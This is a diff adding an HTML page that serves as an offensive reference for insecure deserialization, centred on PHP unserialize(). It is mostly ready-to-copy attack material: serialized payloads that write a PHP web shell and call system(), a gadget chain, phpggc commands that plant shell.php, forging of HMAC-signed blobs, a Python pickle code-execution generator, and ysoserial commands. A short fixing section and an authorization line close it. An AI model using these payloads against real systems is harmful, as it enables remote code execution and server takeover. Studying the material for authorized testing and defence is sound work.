@@ -1,0 +1,269 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+<meta charset="utf-8">
+<meta name="viewport" content="width=device-width, initial-scale=1">
+<title>Insecure deserialization — Reference</title>
+<style>
+:root{
+  --bg:#0a0e14; --panel:#0f1620; --panel2:#0c121b; --code:#070b11;
+  --border:#1c2838; --text:#c9d4df; --muted:#7f8c9b; --soft:#9fb0c0;
+  --accent:#2bd4a0; --accent-d:#1f8f5f; --amber:#e0a54a; --blue:#6cb6ff;
+  --sidebar:272px;
+}
+body.light{
+  --bg:#f5f7fa; --panel:#ffffff; --panel2:#eef1f5; --code:#f4f6f9;
+  --border:#d7dde4; --text:#1b232b; --muted:#5a6672; --soft:#36424e;
+  --accent:#0f8f5f; --accent-d:#0f8f5f; --amber:#b5771a; --blue:#1769c0;
+}
+*{box-sizing:border-box}
+html{scroll-behavior:smooth}
+body{margin:0;background:var(--bg);color:var(--text);
+  font:15px/1.6 -apple-system,BlinkMacSystemFont,"Segoe UI",Roboto,Helvetica,Arial,sans-serif;}
+code,pre{font-family:ui-monospace,SFMono-Regular,Menlo,Consolas,"Liberation Mono",monospace}
+a{color:var(--accent);text-decoration:none} a:hover{text-decoration:underline}
+
+#sidebar{position:fixed;top:0;left:0;width:var(--sidebar);height:100vh;overflow-y:auto;
+  background:var(--panel2);border-right:1px solid var(--border);padding:16px 14px 40px;}
+#sidebar .brand{font-weight:700;font-size:16px;color:var(--text);margin:2px 6px}
+#sidebar .brand span{color:var(--accent)}
+#sidebar .tag{display:block;color:var(--muted);font-size:11px;margin:0 6px 12px}
+.toolbar{display:flex;gap:6px;margin:0 2px 10px}
+.toolbar button{flex:1;background:var(--code);border:1px solid var(--border);color:var(--soft);
+  border-radius:8px;padding:7px;font-size:12px;cursor:pointer}
+.toolbar button:hover{color:var(--accent);border-color:var(--accent-d)}
+#filter{width:100%;padding:8px 10px;margin:0 0 10px;border-radius:8px;border:1px solid var(--border);
+  background:var(--code);color:var(--text);font-size:13px;outline:none}
+#filter:focus{border-color:var(--accent-d)}
+.chips{display:flex;flex-wrap:wrap;gap:5px;margin:0 2px 12px}
+.chip{background:var(--code);border:1px solid var(--border);color:var(--muted);border-radius:20px;
+  padding:3px 10px;font-size:11.5px;cursor:pointer;user-select:none}
+.chip:hover{color:var(--text)}
+.chip.on{background:#10251d;color:var(--accent);border-color:var(--accent-d)}
+body.light .chip.on{background:#e3f3ec}
+#nav a{display:block;padding:5px 10px;border-radius:7px;color:var(--soft);font-size:13.5px;border-left:2px solid transparent}
+#nav a.sub{padding-left:22px;font-size:12.5px;color:var(--muted)}
+#nav a:hover{background:var(--panel);text-decoration:none;color:var(--text)}
+#nav a.active{background:#10251d;color:var(--accent);border-left-color:var(--accent)}
+body.light #nav a.active{background:#e3f3ec}
+#nav a.hidden{display:none}
+
+main{margin-left:var(--sidebar);max-width:1000px;padding:34px 48px 120px}
+.hero{border:1px solid var(--border);background:var(--panel);border-radius:14px;padding:22px 24px;margin-bottom:28px}
+.hero h1{margin:0 0 4px;font-size:26px;color:var(--text)}
+.hero .sub{color:var(--accent);font-weight:600;font-size:14px}
+.hero .meta{color:var(--muted);font-size:12.5px;margin-top:6px}
+
+h1:not(.title){font-size:21px;color:var(--text);margin:40px 0 14px;padding-bottom:9px;border-bottom:1px solid var(--border);scroll-margin-top:20px}
+h1:not(.title)::before{content:"";display:inline-block;width:9px;height:18px;background:var(--accent);border-radius:2px;margin-right:11px;vertical-align:-3px}
+h2{font-size:16px;color:var(--text);margin:26px 0 10px;scroll-margin-top:20px}
+h3{font-size:13.5px;color:var(--accent);margin:18px 0 8px;text-transform:uppercase;letter-spacing:.6px}
+strong{color:var(--text)}
+ul,ol{padding-left:22px} li{margin:4px 0}
+
+.codewrap{position:relative;margin:12px 0}
+pre{background:var(--code);border:1px solid var(--border);border-left:3px solid var(--accent-d);
+  border-radius:10px;padding:14px 16px;overflow-x:auto;margin:0;font-size:12.6px;line-height:1.55}
+pre code{color:var(--text);white-space:pre}
+.ln{display:block}
+.c-cmt{color:var(--muted)}
+.lbl-con{color:var(--accent);font-weight:700}
+.lbl-sin{color:var(--amber);font-weight:700}
+.lbl-alt{color:var(--blue);font-weight:700}
+:not(pre)>code{background:var(--panel2);color:var(--accent);padding:2px 6px;border-radius:5px;font-size:12.5px;border:1px solid var(--border)}
+.copy{position:absolute;top:8px;right:8px;background:var(--panel);color:var(--soft);border:1px solid var(--border);
+  border-radius:7px;font-size:11px;padding:4px 9px;cursor:pointer;opacity:.5;transition:.15s}
+.codewrap:hover .copy{opacity:1}
+.copy:hover,.copy.ok{color:var(--accent);border-color:var(--accent-d)}
+
+table{border-collapse:collapse;width:100%;margin:14px 0;font-size:12.5px;display:block;overflow-x:auto}
+th{background:var(--panel2);color:var(--text);text-align:left;padding:8px 10px;border:1px solid var(--border);white-space:nowrap}
+td{padding:7px 10px;border:1px solid var(--border);color:var(--soft);vertical-align:top}
+tr:nth-child(even) td{background:var(--panel2)}
+td code{white-space:nowrap}
+
+blockquote{border-left:4px solid var(--amber);background:var(--panel2);color:var(--text);margin:14px 0;padding:10px 16px;border-radius:0 10px 10px 0}
+blockquote strong{color:var(--amber)}
+
+/* filtro por motor */
+body[class*="eng-"] .ln[data-eng]{display:none}
+body.eng-mysql .ln[data-eng="mysql"],
+body.eng-postgres .ln[data-eng="postgres"],
+body.eng-mssql .ln[data-eng="mssql"],
+body.eng-oracle .ln[data-eng="oracle"],
+body.eng-sqlite .ln[data-eng="sqlite"]{display:block}
+body[class*="eng-"] .ln.blank{display:none}
+
+#top{position:fixed;right:22px;bottom:22px;background:var(--accent);color:#06281d;border:none;width:42px;height:42px;
+  border-radius:50%;font-size:18px;cursor:pointer;display:none;box-shadow:0 6px 18px rgba(0,0,0,.4)}
+#menu{display:none}
+
+@media(max-width:860px){
+  :root{--sidebar:0px}
+  #sidebar{transform:translateX(-100%);transition:.2s;z-index:50;width:260px;box-shadow:0 0 40px rgba(0,0,0,.6)}
+  #sidebar.open{transform:none}
+  main{margin-left:0;padding:70px 20px 100px}
+  #menu{display:block;position:fixed;top:12px;left:12px;z-index:60;background:var(--panel);border:1px solid var(--border);
+    color:var(--text);border-radius:9px;padding:8px 12px;font-size:14px;cursor:pointer}
+}
+</style>
+</head>
+<body>
+<button id="menu">☰ Contents</button>
+<aside id="sidebar">
+  <div class="brand">Insecure <span>deserialization</span></div>
+  <span class="tag">Deserialization reference · PHP object injection, by what the code does with your object</span>
+  <div class="toolbar">
+    <button id="theme">☀ / ☾ Theme</button>
+  </div>
+  <input id="filter" type="text" placeholder="Filter sections…" autocomplete="off">
+  <nav id="nav"></nav>
+</aside>
+<main>
+  <div class="hero">
+    <h1>Insecure deserialization — Reference</h1>
+    <div class="sub">The application rebuilds whatever you describe. Describe something it did not expect</div>
+  </div>
+  <div id="content">
+<p>A practical reference for <strong>insecure deserialization</strong>, centred on PHP's <code>unserialize()</code>, with the fingerprints of the other languages at the end. Use only on systems you are authorized to test.</p>
+<h1 id="workflow">Workflow</h1>
+<pre><code><span class="ln">1. Spot the blob: a cookie, a hidden field, a parameter, an API field, a file.</span><span class="ln">2. Decode it and read it. What class is it, what properties does it have?</span><span class="ln">3. Change a value. Change a type. Does the application notice?</span><span class="ln">4. Which classes exist on the other side, and which of their methods run by themselves?</span><span class="ln">5. Follow each of those methods: what does it call, on what, with which of your properties?</span><span class="ln">6. Signed or encrypted? Look for the key, or for something that signs for you.</span></code></pre>
+<h1 id="recognising-it">Recognising it</h1>
+<table>
+<thead><tr><th>It starts with</th><th>It is</th></tr></thead>
+<tbody>
+<tr><td><code>O:4:"User":2:{</code> · <code>a:2:{i:0;s:</code> · base64 <code>Tzo</code> <code>YTo</code></td><td>PHP <code>serialize()</code></td></tr>
+<tr><td><code>rO0AB</code> (base64) · <code>ac ed 00 05</code> (hex)</td><td>Java <code>ObjectOutputStream</code></td></tr>
+<tr><td><code>gASV</code> · <code>gAN</code> · <code>KGRw</code> (base64) · <code>\x80\x04</code></td><td>Python <code>pickle</code></td></tr>
+<tr><td><code>AAEAAAD/////</code> · <code>__VIEWSTATE</code></td><td>.NET <code>BinaryFormatter</code> / ViewState</td></tr>
+<tr><td><code>BAh</code> (base64) · <code>\x04\x08</code></td><td>Ruby <code>Marshal</code></td></tr>
+<tr><td><code>{"$type":"…"}</code> · <code>{"@class":"…"}</code></td><td>JSON with type names (Json.NET, Jackson)</td></tr>
+</tbody>
+</table>
+<p>A test that breaks nothing: ask for a class that cannot exist and read the error.</p>
+<h1 id="reading-and-changing">Reading and changing</h1>
+<pre><code><span class="ln">O:6:"Ticket":3:{s:5:"owner";s:5:"guest";s:3:"box";i:7;s:3:"vip";b:0;}</span></code></pre>
+<table>
+<thead><tr><th>Piece</th><th>Means</th></tr></thead>
+<tbody>
+<tr><td><code>O:6:"Ticket":3:{…}</code></td><td>an object, class name of 6 bytes, 3 properties</td></tr>
+<tr><td><code>s:5:"guest";</code></td><td>a string of 5 <strong>bytes</strong></td></tr>
+<tr><td><code>i:7;</code> <code>d:1.5;</code> <code>b:1;</code> <code>N;</code></td><td>integer, float, boolean, null</td></tr>
+<tr><td><code>a:2:{i:0;s:1:"a";i:1;s:1:"b";}</code></td><td>an array: key, value, key, value</td></tr>
+<tr><td><code>R:2;</code> <code>r:2;</code></td><td>a reference to the 2nd value written (the outer object is number 1)</td></tr>
+<tr><td><code>s:7:"\0*\0name";</code></td><td>a protected property · <code>s:12:"\0Ticket\0name";</code> a private one</td></tr>
+</tbody>
+</table>
+<pre><code><span class="ln">echo "$TICKET" | base64 --decode                               # read</span><span class="ln">printf '%s' 'O:6:"Ticket":…' | base64 | tr -d '\n'          # write</span></code></pre>
+<p>Things to try before any gadget: flip a boolean, change an id or a role, change a <strong>type</strong> (<code>b:1;</code> equals any non-empty string under <code>==</code>, <code>i:0;</code> equals <code>"0"</code> and <code>null</code>), point one property at another with <code>R:n;</code>.</p>
+<h1 id="magic-methods">Magic methods</h1>
+<p>The methods PHP calls by itself. They are where an object you sent starts running code.</p>
+<table>
+<thead><tr><th>Method</th><th>Runs when</th></tr></thead>
+<tbody>
+<tr><td><code>__wakeup()</code> · <code>__unserialize()</code></td><td>inside <code>unserialize()</code>, as soon as the object is built</td></tr>
+<tr><td><code>__destruct()</code></td><td>when the object is destroyed: end of the request, or as soon as nothing refers to it</td></tr>
+<tr><td><code>__toString()</code></td><td>the object is used as text: <code>echo</code>, <code>.</code>, <code>in_array</code>, <code>strlen</code>, a file name</td></tr>
+<tr><td><code>__call()</code> · <code>__callStatic()</code></td><td>a method that does not exist is called on it</td></tr>
+<tr><td><code>__get()</code> · <code>__set()</code> · <code>__isset()</code></td><td>a property that does not exist is read, written or tested</td></tr>
+<tr><td><code>__invoke()</code></td><td>the object is called like a function</td></tr>
+</tbody>
+</table>
+<p>The object does not need to be of the class the application expects. It is built, and its magic methods run, before the application has a chance to look at it.</p>
+<p>What to look for inside those methods:</p>
+<pre><code><span class="ln">file_put_contents($this-&gt;a, $this-&gt;b)      write a file: a web shell</span><span class="ln">file_get_contents($this-&gt;a)  include       read a file, or run one</span><span class="ln">unlink($this-&gt;a)                           delete a file</span><span class="ln">($this-&gt;a)($this-&gt;b)   call_user_func      any function: system, passthru, file_put_contents</span><span class="ln">eval  system  exec  shell_exec  popen      directly</span><span class="ln">$this-&gt;a-&gt;method()                         the next link of a chain</span></code></pre>
+<pre><code><span class="ln">O:7:"Receipt":2:{s:4:"book";s:12:"public/x.php";s:4:"line";s:26:"&lt;?php system($_GET[0]); ?&gt;";}</span><span class="ln">O:4:"Bell":3:{s:4:"tune";s:6:"system";s:5:"words";s:2:"id";s:5:"sound";s:0:"";}</span></code></pre>
+<h1 id="chains">Chains</h1>
+<p>When no magic method is dangerous alone, connect them: a method that runs by itself calls a method on a property, and you choose which class that property is.</p>
+<pre><code><span class="ln">Hanger::__destruct()      →  $this-&gt;holds-&gt;describe()</span><span class="ln">Brush::describe()         →  ($this-&gt;stroke)($this-&gt;cloth)</span><span class="ln blank">&nbsp;</span><span class="ln">O:6:"Hanger":1:{s:5:"holds";O:5:"Brush":2:{s:6:"stroke";s:6:"system";s:5:"cloth";s:2:"id";}}</span></code></pre>
+<p>Work backwards: list every dangerous call (the sinks), then every method that reaches one with properties as arguments, then a magic method that calls a method of that name.</p>
+<p>With a framework on the other side the chains are already written:</p>
+<pre><code><span class="ln">phpggc -l                                  # every known chain, by framework and version</span><span class="ln">phpggc -l laravel</span><span class="ln">phpggc Monolog/RCE1 system id -b           # -b base64, -u URL-encoded, -j JSON</span><span class="ln">phpggc --fast-destruct Guzzle/FW1 /var/www/html/shell.php ./shell.php</span></code></pre>
+<h1 id="signed">Signed or encrypted</h1>
+<pre><code><span class="ln">P='O:5:"Stamp":…'</span><span class="ln">printf '%s.%s' "$(printf '%s' "$P" | base64 | tr -d '\n')" "$(printf '%s' "$P" | openssl dgst -sha256 -hmac 'KEY' -r | cut -d' ' -f1)"</span></code></pre>
+<table>
+<thead><tr><th>Where the key comes from</th><th></th></tr></thead>
+<tbody>
+<tr><td>the sample configuration, never changed</td><td>installation notes, the project's repository, <code>config.sample.php</code>, <code>.env.example</code></td></tr>
+<tr><td>leaked</td><td><code>.env</code>, a backup, an exposed <code>.git</code>, an error page, <code>phpinfo()</code></td></tr>
+<tr><td>a framework's own</td><td>Laravel <code>APP_KEY</code>, Symfony <code>APP_SECRET</code>, ASP.NET <code>machineKey</code></td></tr>
+<tr><td>weak</td><td>a word from a list: <code>hashcat -m 1450</code> for HMAC-SHA256</td></tr>
+</tbody>
+</table>
+<p>No key? Look for a place where the application signs something you control.</p>
+<h1 id="after-serialize">Changed after serialize</h1>
+<p><code>serialize()</code> writes the length of every string. If the text is changed afterwards (a word removed, a character doubled, an encoding fixed), lengths and contents no longer agree, and the reader goes by the lengths.</p>
+<pre><code><span class="ln">serialize:   O:6:"Ticket":2:{s:5:"owner";s:21:"furfurfurfurfurfurfur";s:4:"coat";s:38:"xx";s:4:"coat";s:1:"c";s:3:"vip";b:1;}";}</span><span class="ln">remove fur:  O:6:"Ticket":2:{s:5:"owner";s:21:"";s:4:"coat";s:38:"xx";s:4:"coat";s:1:"c";s:3:"vip";b:1;}";}</span><span class="ln">                                              └──── 21 bytes ────┘└────── read as structure ──────┘</span></code></pre>
+<ul>
+<li><strong>The filter removes text</strong> (the string gets shorter): the field swallows what follows it.</li>
+</ul>
+<p>Put the removed word in one field until the swallowed bytes reach into the next field, and write the rest of the object in that next field.</p>
+<ul>
+<li><strong>The filter adds text</strong> (the string gets longer): the field ends early. Close it yourself</li>
+</ul>
+<p>and write the rest of the object in the same field: each added byte is one byte of yours pushed out of the string.</p>
+<ul>
+<li>Count bytes, not characters. Pad with a letter or two until the numbers divide.</li>
+<li>What you write there can be an object, not only values.</li>
+<li>Anything after the closing <code>}</code> is ignored.</li>
+</ul>
+<h1 id="php-sessions-and-phar">PHP sessions and phar</h1>
+<pre><code><span class="ln">session.serialize_handler = php            name|s:5:"guest";        the other handler: php_serialize  a:1:{…}</span></code></pre>
+<p>Two pages that use different handlers read each other's session files differently: a <code>|</code> in a value starts an object. Session files themselves are unserialized: with a file write or an upload into the session folder, the file is the payload.</p>
+<p>Before PHP 8.0, any file function on a <code>phar://</code> path unserialized the archive's metadata (<code>file_exists('phar://upload.jpg')</code>). From 8.0 on it does not happen by itself.</p>
+<h1 id="other-languages">Other languages</h1>
+<pre><code><span class="ln">import pickle, base64, os</span><span class="ln">class P:</span><span class="ln">    def __reduce__(self): return (os.system, ("id",))</span><span class="ln">print(base64.b64encode(pickle.dumps(P())).decode())            # Python: pickle runs code by design</span></code></pre>
+<pre><code><span class="ln">java -jar ysoserial.jar CommonsCollections6 'id' | base64 -w0   # Java: the chain has to be on the classpath</span><span class="ln">java -jar ysoserial.jar URLDNS http://ATTACKER/                 # a DNS lookup proves it without any library</span><span class="ln">ysoserial.exe -g TypeConfuseDelegate -f BinaryFormatter -c "whoami"     # .NET</span></code></pre>
+<h1 id="reporting-and-fixing">Reporting and fixing</h1>
+<ul>
+<li>Show the smallest proof: a class that does not exist, then one harmless command.</li>
+<li>Do not unserialize what the client can touch. Use JSON, and build your objects yourself.</li>
+<li>If you must: <code>unserialize($data, ['allowed_classes' =&gt; false])</code>, or a short list of classes.</li>
+<li>Sign before anything else and check before anything else, with a key that is yours.</li>
+<li>Never change a serialized string. Filter the values first, serialize last.</li>
+<li>Compare with <code>===</code>.</li>
+</ul>
+  </div>
+</main>
+<button id="top" title="Top">↑</button>
+<script>
+const content=document.getElementById('content'), nav=document.getElementById('nav');
+const heads=[...content.querySelectorAll('h1,h2')];
+heads.forEach(h=>{const a=document.createElement('a');a.href='#'+h.id;a.textContent=h.textContent;
+  if(h.tagName==='H2')a.className='sub';a.dataset.id=h.id;nav.appendChild(a);});
+const links=[...nav.querySelectorAll('a')], byId={}; links.forEach(l=>byId[l.dataset.id]=l);
+const io=new IntersectionObserver(es=>es.forEach(e=>{if(e.isIntersecting){
+  links.forEach(l=>l.classList.remove('active'));const l=byId[e.target.id];
+  if(l){l.classList.add('active');l.scrollIntoView({block:'nearest'});}}}),
+  {rootMargin:'-10% 0px -80% 0px'});
+heads.forEach(h=>io.observe(h));
+
+content.querySelectorAll('pre').forEach(pre=>{
+  const w=document.createElement('div');w.className='codewrap';
+  pre.parentNode.insertBefore(w,pre);w.appendChild(pre);
+  const b=document.createElement('button');b.className='copy';b.textContent='copy';
+  b.onclick=()=>{navigator.clipboard.writeText(pre.innerText).then(()=>{
+    b.textContent='copied';b.classList.add('ok');
+    setTimeout(()=>{b.textContent='copy';b.classList.remove('ok');},1200);}).catch(()=>{});};
+  w.appendChild(b);});
+
+const f=document.getElementById('filter');
+f.addEventListener('input',()=>{const q=f.value.trim().toLowerCase();
+  links.forEach(l=>l.classList.toggle('hidden', q && !l.textContent.toLowerCase().includes(q)));});
+
+const KEY='websec-reference-theme';
+try{if(localStorage.getItem(KEY)==='light')document.body.classList.add('light');}catch(_){}
+document.getElementById('theme').onclick=()=>{
+  document.body.classList.toggle('light');
+  try{localStorage.setItem(KEY, document.body.classList.contains('light')?'light':'dark');}catch(_){}
+};
+
+const topBtn=document.getElementById('top');
+addEventListener('scroll',()=>{topBtn.style.display=scrollY>500?'block':'none';});
+topBtn.onclick=()=>scrollTo({top:0,behavior:'smooth'});
+const menu=document.getElementById('menu'), sb=document.getElementById('sidebar');
+menu.onclick=()=>sb.classList.toggle('open');
+nav.addEventListener('click',e=>{if(e.target.tagName==='A')sb.classList.remove('open');});
+</script>
+</body>
+</html>
